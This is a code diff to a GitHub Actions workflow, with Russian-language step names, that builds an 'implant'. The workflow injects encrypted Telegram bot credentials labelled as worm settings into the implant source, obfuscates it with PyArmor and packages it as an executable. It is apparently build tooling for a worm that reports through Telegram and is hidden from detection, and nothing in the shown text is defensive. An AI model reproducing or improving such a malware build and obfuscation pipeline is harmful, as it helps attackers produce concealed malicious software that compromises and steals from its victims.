@@ -62,13 +62,15 @@ jobs:
           pip install -r implant/requirements.txt
           pip install pyinstaller pyarmor
 
-      - name: Шифрование настроек + обфускация PyArmor
+      - name: Шифрование настроек
         env:
           WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
           WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
         run: |
-          python build.py --enc "%WORM_TG_TOKEN%" "%WORM_TG_CHAT%" > enc.txt
-          python -c "import re; data=open('implant/implant.py',encoding='utf-8').read(); enc=open('enc.txt',encoding='utf-8').read(); tok=re.search(r'TOKEN_B64 = (.+)',enc).group(1).strip(); chat=re.search(r'CHAT_B64 = (.+)',enc).group(1).strip(); data=data.replace('ВСТАВЬ_TOKEN_B64',tok).replace('ВСТАВЬ_CHAT_B64',chat); open('implant/enc.py','w',encoding='utf-8').write(data)"
+          python -c "import os; from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('implant/enc.py','w',encoding='utf-8').write(data)"
+
+      - name: Обфускация PyArmor
+        run: |
           pyarmor gen -O dist_obf implant/enc.py
 
       - name: Сборка exe из обфусцированного
